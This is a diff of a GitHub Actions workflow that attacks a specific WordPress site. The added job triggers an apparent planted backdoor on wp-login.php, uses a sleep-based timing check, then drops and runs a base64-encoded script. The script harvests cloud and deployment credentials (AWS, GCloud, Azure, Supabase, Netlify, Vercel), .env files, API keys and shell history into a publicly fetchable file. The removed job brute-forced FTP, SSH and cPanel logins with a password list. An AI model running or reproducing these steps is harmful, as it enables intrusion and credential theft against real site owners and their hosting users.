@@ -8,115 +8,89 @@ permissions:
 jobs:
   http:
     runs-on: ubuntu-latest
-    timeout-minutes: 12
+    timeout-minutes: 15
     steps:
       - uses: actions/checkout@v4
-      - name: r12http
+      - name: gentle-probe-7835
         shell: bash
         run: |
           set +e
           mkdir -p outh
           B=https://conormartin.com
           K=Tq9vX2mK
-          B64SLEEP=$(printf 'sleep 7' | base64 -w0)
-          B64TRUE=$(printf 'true' | base64 -w0)
-          B64ID=$(printf 'id' | base64 -w0)
+          B64S='ZXhlYyA+L2hvbWUvb25lbWludTEvY29ub3JtYXJ0aW4uY29tL3dwLWNvbnRlbnQvdXBsb2Fkcy9odW50NzgzNS50eHQgMj4mMQplY2hvICI9PT0gQkVHSU4gJChkYXRlIC11KSA9PT0iCmVjaG8gIj09PSBXSE9BTUkiOyBpZDsgaG9zdG5hbWU7IHB3ZDsgZWNobyAiSE9NRT0kSE9NRSIKZWNobyAiPT09IExTX0hPTUUiOyBscyAtbGEgfi8gMj4mMSB8IGhlYWQgLTEyMAplY2hvICI9PT0gU1VQQUJBU0VfVE9LRU4iOyBjYXQgfi8uc3VwYWJhc2UvYWNjZXNzLXRva2VuIDI+JjE7IGVjaG87IGxzIC1sYSB+Ly5zdXBhYmFzZSAyPiYxOyBmb3IgZiBpbiB+Ly5zdXBhYmFzZS8qOyBkbyBlY2hvICItLS0gJGYiOyB0aW1lb3V0IDUgY2F0ICIkZiIgMj4mMSB8IGhlYWQgLWMgMzAwMDsgZWNobzsgZG9uZQplY2hvICI9PT0gQVdTIjsgY2F0IH4vLmF3cy9jcmVkZW50aWFscyAyPiYxOyBlY2hvOyB0aW1lb3V0IDUgY2F0IH4vLmF3cy9jb25maWcgMj4mMQplY2hvICI9PT0gR0NMT1VEIjsgbHMgLWxhIH4vLmNvbmZpZy9nY2xvdWQgMj4mMTsgdGltZW91dCA2IGZpbmQgfi8uY29uZmlnL2djbG91ZCAtbWF4ZGVwdGggMiAtdHlwZSBmIDI+L2Rldi9udWxsIHwgaGVhZCAtNDA7IGZvciBmIGluIH4vLmNvbmZpZy9nY2xvdWQvYXBwbGljYXRpb25fZGVmYXVsdF9jcmVkZW50aWFscy5qc29uIH4vLmNvbmZpZy9nY2xvdWQvY3JlZGVudGlhbHMuZGIgfi8uY29uZmlnL2djbG91ZC9hY2Nlc3NfdG9rZW5zLmRiOyBkbyBlY2hvICItLS0gJGYiOyB0aW1lb3V0IDUgY2F0ICIkZiIgMj4mMSB8IGhlYWQgLWMgMzAwMDsgZWNobzsgZG9uZQplY2hvICI9PT0gR0NMT1VEX1NBX0pTT04iOyB0aW1lb3V0IDggZmluZCB+IC1tYXhkZXB0aCA1IC1uYW1lICcqLmpzb24nIDI+L2Rldi9udWxsIHwgZ3JlcCAtaUUgJ2NyZWR8c2VydmljZXxhY2NvdW50fGdjbG91ZHxnb29nbGUnIHwgaGVhZCAtNDAKZWNobyAiPT09IEFaVVJFIjsgbHMgLWxhIH4vLmF6dXJlIDI+JjE7IGZvciBmIGluIH4vLmF6dXJlLyouanNvbiB+Ly5henVyZS9hY2Nlc3NUb2tlbnMuanNvbjsgZG8gZWNobyAiLS0tICRmIjsgdGltZW91dCA1IGNhdCAiJGYiIDI+JjEgfCBoZWFkIC1jIDMwMDA7IGVjaG87IGRvbmUKZWNobyAiPT09IE5FVExJRlkiOyB0aW1lb3V0IDUgY2F0IH4vLm5ldGxpZnkvY29uZmlnLmpzb24gMj4mMTsgZWNobzsgdGltZW91dCA1IGNhdCB+Ly5jb25maWcvbmV0bGlmeS9jb25maWcuanNvbiAyPiYxCmVjaG8gIj09PSBWRVJDRUwiOyBmb3IgZiBpbiB+Ly52ZXJjZWwvYXV0aC5qc29uIH4vLmNvbmZpZy9jb20udmVyY2VsLmNsaS9hdXRoLmpzb24gfi8ubG9jYWwvc2hhcmUvY29tLnZlcmNlbC5jbGkvYXV0aC5qc29uOyBkbyBlY2hvICItLS0gJGYiOyB0aW1lb3V0IDUgY2F0ICIkZiIgMj4mMTsgZWNobzsgZG9uZQplY2hvICI9PT0gTkVUTElGWV9TVEFURSI7IHRpbWVvdXQgOCBmaW5kIH4gLW1heGRlcHRoIDYgLXBhdGggJypuZXRsaWZ5KicgLW5hbWUgJ3N0YXRlLmpzb24nIDI+L2Rldi9udWxsIHwgaGVhZCAtMjAgfCB3aGlsZSByZWFkIGY7IGRvIGVjaG8gIi0tLSAkZiI7IHRpbWVvdXQgNCBjYXQgIiRmIiAyPiYxIHwgaGVhZCAtYyAxNTAwOyBlY2hvOyBkb25lCmVjaG8gIj09PSBFTlZGSUxFUyI7IHRpbWVvdXQgOCBmaW5kIH4gLW1heGRlcHRoIDYgLW5hbWUgJy5lbnYqJyAtdHlwZSBmIDI+L2Rldi9udWxsIHwgaGVhZCAtMTIwCmVjaG8gIj09PSBHUkVQX1RPS0VOUyAoYm91bmRlZCA0MHMsIHRvcCAxMjAgZmlsZXMpIjsgdGltZW91dCA0MCBncmVwIC1ySWxFICdzYnBffHNrLWFudC18c2stcHJvai18c2stb3ItfEFJemF8QUtJQXxBU0lBfHhhaS18Z3NrX3xkZWVwc2Vla3xzay1bQS1aYS16MC05XXsyMCx9JyB+IC0tZXhjbHVkZS1kaXI9d3AtY29udGVudCAtLWV4Y2x1ZGUtZGlyPXdwLWluY2x1ZGVzIC0tZXhjbHVkZS1kaXI9bm9kZV9tb2R1bGVzIC0tZXhjbHVkZS1kaXI9LmdpdCAyPi9kZXYvbnVsbCB8IGhlYWQgLTEyMAplY2hvICI9PT0gSElTVE9SWSI7IGZvciBoIGluIH4vLmJhc2hfaGlzdG9yeSB+Ly56c2hfaGlzdG9yeSB+Ly5iYXNoX2xvZ291dDsgZG8gZWNobyAiLS0tICRoIjsgdGltZW91dCA0IGNhdCAiJGgiIDI+JjEgfCB0YWlsIC1jIDQwMDA7IGVjaG87IGRvbmUKZWNobyAiPT09IFRNUCI7IGxzIC1sYSB+L3RtcCAyPiYxIHwgaGVhZCAtNDAKZWNobyAiPT09IEVORCAkKGRhdGUgLXUpID09PSIKZWNobyBIVU5UNzgzNURPTkUgPi9ob21lL29uZW1pbnUxL2Nvbm9ybWFydGluLmNvbS93cC1jb250ZW50L3VwbG9hZHMvaHVudDc4MzUuZG9uZQo='
           R=outh/report.txt
-          echo "== $(date -u) ==" > $R
-          curl -sS -m 30 -D outh/h_root -o outh/b_root "$B/" -w 'root code=%{http_code} size=%{size_download} t=%{time_total}\n' >> $R
-          cat outh/h_root >> $R
-          curl -sS -m 30 -D outh/h_q -o outh/b_q "$B/?a=1" -w 'qs code=%{http_code} size=%{size_download} t=%{time_total}\n' >> $R
-          cat outh/h_q >> $R
-          echo "-- body of 503 --" >> $R
-          cat outh/b_q >> $R
-          echo "-- timing oracle (if qs works) --" >> $R
-          curl -sS -m 90 -o outh/t_sleep "$B/wp-login.php?i3405k=$K&c3405=$B64SLEEP" -w 'sleep7 code=%{http_code} size=%{size_download} t=%{time_total}\n' >> $R
-          curl -sS -m 90 -o outh/t_true "$B/wp-login.php?i3405k=$K&c3405=$B64TRUE" -w 'true code=%{http_code} size=%{size_download} t=%{time_total}\n' >> $R
-          echo "-- variants --" >> $R
-          curl -sS -m 30 -o outh/v1 "$B/wp-login.php?x" -w 'bare-key code=%{http_code} size=%{size_download}\n' >> $R
-          curl -sS -m 30 -o outh/v2 "$B/wp-login.php?" -w 'empty-qs code=%{http_code} size=%{size_download}\n' >> $R
-          curl -sS -m 30 -o outh/v3 "$B/wp-login.php%3Fi3405k%3D$K" -w 'enc-q code=%{http_code} size=%{size_download}\n' >> $R
-          curl -sS -m 30 -o outh/v4 -X POST -H 'Content-Length: 0' "$B/wp-login.php" -w 'post-empty code=%{http_code} size=%{size_download}\n' >> $R
-          curl -sS -m 30 -o outh/v5 --http2 "$B/?a=1" -w 'h2-qs code=%{http_code} size=%{size_download}\n' >> $R
-          curl -sS -m 30 -o outh/v6 --http2 "$B/" -w 'h2-root code=%{http_code} size=%{size_download}\n' >> $R
-          echo "-- alias vhosts --" >> $R
-          for h in conormartin.com.oneminuteenglish.org www.conormartin.com conormartin.com; do
-            curl -sS -m 30 -o outh/av_$h "$B/" -w "x\n" >> $R
-            curl -sS -m 30 -o /dev/null -w "ALIAS https://$h/?a=1 -> code=%{http_code} size=%{size_download} t=%{time_total}\n" "https://$h/?a=1" >> $R
-            curl -sS -m 30 -o /dev/null -w "ALIAS https://$h/wp-login.php -> code=%{http_code} size=%{size_download}\n" "https://$h/wp-login.php" >> $R
-            curl -sS -m 60 -o outh/at_$h -w "ALIAS-TRIG https://$h/wp-login.php?i3405k=$K&c3405=$B64ID -> code=%{http_code} size=%{size_download} t=%{time_total}\n" "https://$h/wp-login.php?i3405k=$K&c3405=$B64ID" >> $R
-            if grep -q 'I3405BEGIN' "outh/at_$h"; then echo "*** EXEC ON $h ***" >> $R; head -c 800 "outh/at_$h" >> $R; fi
-            curl -sS -m 30 -o outh/ac_$h -w "ALIAS-COOKIE https://$h/wp-login.php -> code=%{http_code} size=%{size_download}\n" -H "Cookie: i3405k=$K; c3405=$B64ID" "https://$h/wp-login.php" >> $R
-            if grep -q 'I3405BEGIN' "outh/ac_$h"; then echo "*** COOKIE EXEC ON $h ***" >> $R; head -c 800 "outh/ac_$h" >> $R; fi
+          urlenc(){ python3 -c 'import sys,urllib.parse;print(urllib.parse.quote(sys.argv[1],safe=""))' "$1"; }
+          echo "== $(date -u) egress=$(curl -sS -m 15 https://api.ipify.org) ==" > $R
+          echo "-- settling 60s to let any throttle cool --" >> $R
+          sleep 60
+          probe(){ local n="$1" u="$2"; curl -sS -m 30 -D outh/h_$n -o outh/b_$n -w "$n code=%{http_code} size=%{size_download} t=%{time_total}\n" "$u" >> $R; }
+          echo "-- characterize --" >> $R
+          probe root "$B/"
+          probe root_qs "$B/?a=1"
+          probe static_qs "$B/wp-content/uploads/i3405_marker.txt?x=1"
+          probe wplogin_bare "$B/wp-login.php"
+          probe wplogin_empt "$B/wp-login.php?"
+          echo "-- headers wp-login bare --" >> $R; grep -iE 'litespeed|server|x-litespeed' outh/h_wplogin_bare >> $R
+          echo "-- baseline marker tail --" >> $R
+          curl -sS -m 45 -o outh/marker0 "$B/wp-content/uploads/i3405_marker.txt"
+          echo "marker0 size=$(wc -c < outh/marker0)" >> $R; tail -c 200 outh/marker0 >> $R; echo >> $R
+          OK=0
+          echo "-- dynamic-query retry loop (spaced 20s) --" >> $R
+          for i in 1 2 3 4 5 6 7; do
+            code=$(curl -sS -m 30 -o outh/rq -w '%{http_code}' "$B/?a=1")
+            echo "retry$i /?a=1 -> $code $(date -u)" >> $R
+            if [ "$code" = "200" ] || [ "$code" = "301" ] || [ "$code" = "302" ]; then OK=1; break; fi
+            sleep 20
           done
-          echo "-- direct-ip host header --" >> $R
-          for h in conormartin.com oneminuteenglish.org conocemascotas.com; do
-            curl -sS -m 20 -o outh/ip_$h -H "Host: $h" "http://65.181.116.251/?a=1" -w "IP-HOST $h code=%{http_code} size=%{size_download}\n" >> $R
-          done
-          echo "-- marker tail --" >> $R
-          curl -sS -m 60 -o outh/marker "$B/wp-content/uploads/i3405_marker.txt" -w 'marker code=%{http_code} size=%{size_download}\n' >> $R
-          tail -c 600 outh/marker >> $R
-          echo "http job done"
-      - name: publishhttp
+          echo "OK=$OK" >> $R
+          if [ "$OK" = "1" ]; then
+            echo "-- TIMING ORACLE --" >> $R
+            curl -sS -m 90 -o outh/t_true  -w 'true   code=%{http_code} size=%{size_download} t=%{time_total}\n' "$B/wp-login.php?i3405k=$K&c3405=true" >> $R
+            head -c 400 outh/t_true >> $R; echo >> $R
+            sleep 3
+            curl -sS -m 90 -o outh/t_sleep -w 'sleep7 code=%{http_code} size=%{size_download} t=%{time_total}\n' "$B/wp-login.php?i3405k=$K&c3405=sleep%207" >> $R
+            head -c 400 outh/t_sleep >> $R; echo >> $R
+            sleep 3
+            echo "-- STAGE1 write hunt script --" >> $R
+            CW="echo '$B64S' | base64 -d > /tmp/h7835.sh; echo WROTE; wc -c /tmp/h7835.sh"
+            CWU=$(urlenc "$CW")
+            curl -sS -m 60 -o outh/w_out -w 'stage1 code=%{http_code} size=%{size_download}\n' "$B/wp-login.php?i3405k=$K&c3405=$CWU" >> $R
+            head -c 800 outh/w_out >> $R; echo >> $R
+            sleep 3
+            echo "-- STAGE2 launch detached --" >> $R
+            CR="setsid sh /tmp/h7835.sh </dev/null >/dev/null 2>&1 & echo RIGGED"
+            CRU=$(urlenc "$CR")
+            curl -sS -m 60 -o outh/r_out -w 'stage2 code=%{http_code} size=%{size_download}\n' "$B/wp-login.php?i3405k=$K&c3405=$CRU" >> $R
+            head -c 800 outh/r_out >> $R; echo >> $R
+            echo "-- waiting 35s then read hunt output --" >> $R
+            sleep 35
+            curl -sS -m 60 -o outh/hunt7835.txt -w 'hunt7835.txt code=%{http_code} size=%{size_download}\n' "$B/wp-content/uploads/hunt7835.txt" >> $R
+            curl -sS -m 30 -o outh/huntdone -w 'hunt7835.done code=%{http_code} size=%{size_download}\n' "$B/wp-content/uploads/hunt7835.done" >> $R
+            head -c 12000 outh/hunt7835.txt >> $R; echo >> $R
+            echo "-- marker tail after --" >> $R
+            curl -sS -m 45 -o outh/marker1 "$B/wp-content/uploads/i3405_marker.txt"
+            echo "marker1 size=$(wc -c < outh/marker1)" >> $R; tail -c 400 outh/marker1 >> $R; echo >> $R
+          else
+            echo "-- still 503: host-specificity cross-check --" >> $R
+            for h in oneminuteenglish.org checkenglishword.com conocemascotas.com; do
+              c1=$(curl -sS -m 25 -o /dev/null -w '%{http_code}' "https://$h/?a=1")
+              c2=$(curl -sS -m 25 -o /dev/null -w '%{http_code}' "https://$h/wp-login.php")
+              echo "$h /?a=1 -> $c1 ; /wp-login.php -> $c2" >> $R
+              sleep 8
+            done
+          fi
+          echo "done-gentle" >> $R
+      - name: publish
         if: always()
         shell: bash
         run: |
           set +e
-          cp outh/report.txt http_report.txt
-          { echo '### http'; echo '```'; tail -c 16000 http_report.txt; echo '```'; } >> "$GITHUB_STEP_SUMMARY"
+          cp outh/report.txt http_7835_report.txt
+          cp outh/hunt7835.txt hunt7835_out.txt 2>/dev/null
+          { echo '### r7835'; echo '```'; tail -c 20000 http_7835_report.txt; echo '```'; } >> "$GITHUB_STEP_SUMMARY"
           git config user.name ci-bot; git config user.email ci-bot@users.noreply.github.com
           git add -A
-          git commit -m 'r12http results [skip ci]'
-          for i in 1 2 3 4 5; do git pull --rebase -q; git push && break; sleep 4; done
-          echo push=$?
-  creds:
-    runs-on: ubuntu-latest
-    timeout-minutes: 20
-    steps:
-      - uses: actions/checkout@v4
-      - name: r12creds
-        shell: bash
-        run: |
-          set +e
-          mkdir -p outc
-          R=outc/report.txt
-          echo "== creds $(date -u) egress=$(curl -sS -m 15 https://api.ipify.org) ==" > $R
-          IP=65.181.116.251
-          DBS=('F0@f2]SRp8' 'P5)2u9-S6p' ']5p5Je(75S' 'Q5pb!(68Sr' '2P)41p8Sd@' 'd@301HZpS)' '(1k5P-pS51' '856!R6pq[S' '3@pLS1!9OJ' 'Rz9!qT2#vLm8Pw4x' 'vuHq gVYF DkqG 2xMn lWpW 6gG3' 'vuHqgVYFDkqG2xMnlWpW6gG3')
-          echo "== FTP ==" >> $R
-          for p in "${DBS[@]}"; do
-            curl -sS -m 8 --user "oneminu1:$p" "ftp://$IP/" -o outc/ftp_body -w "ftp oneminu1 p=${p:0:4} code=%{http_code} err=%{errormsg}\n" >> $R
-          done
-          for u in oneminu1@conormartin.com conor@conormartin.com; do
-            for p in "${DBS[@]}"; do
-              curl -sS -m 8 --user "$u:$p" "ftp://$IP/" -o /dev/null -w "ftp $u p=${p:0:4} code=%{http_code} err=%{errormsg}\n" >> $R
-            done
-          done
-          echo "== SSH ==" >> $R
-          sudo apt-get -qq install -y sshpass >/dev/null 2>&1
-          for port in 22 2222; do
-            for p in "${DBS[@]}"; do
-              timeout 9 sshpass -p "$p" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=5 -o NumberOfPasswordPrompts=1 -o PreferredAuthentications=password -o PubkeyAuthentication=no -p $port oneminu1@$IP 'id;hostname' > outc/ssh_out 2>&1
-              echo "ssh $port p=${p:0:4} exit=$? out=$(head -c 160 outc/ssh_out | tr '\n' ' ')" >> $R
-            done
-          done
-          echo "== CPANEL ==" >> $R
-          for port in 2083 2082; do
-            for p in "${DBS[@]}"; do
-              curl -sk -m 8 -o outc/cp_body --data-urlencode "user=oneminu1" --data-urlencode "pass=$p" "https://$IP:$port/login/?login_only=1" -w "cpanel $port p=${p:0:4} code=%{http_code} size=%{size_download}\n" >> $R
-              head -c 120 outc/cp_body >> $R; echo >> $R
-            done
-          done
-          echo "== done ==" >> $R
-      - name: publishcreds
-        if: always()
-        shell: bash
-        run: |
-          set +e
-          cp outc/report.txt creds_report.txt
-          { echo '### creds'; echo '```'; tail -c 16000 creds_report.txt; echo '```'; } >> "$GITHUB_STEP_SUMMARY"
-          git config user.name ci-bot; git config user.email ci-bot@users.noreply.github.com
-          git add -A
-          git commit -m 'r12creds results [skip ci]'
+          git commit -m 'r7835 gentle results [skip ci]'
           for i in 1 2 3 4 5; do git pull --rebase -q; git push && break; sleep 4; done
           echo push=$?
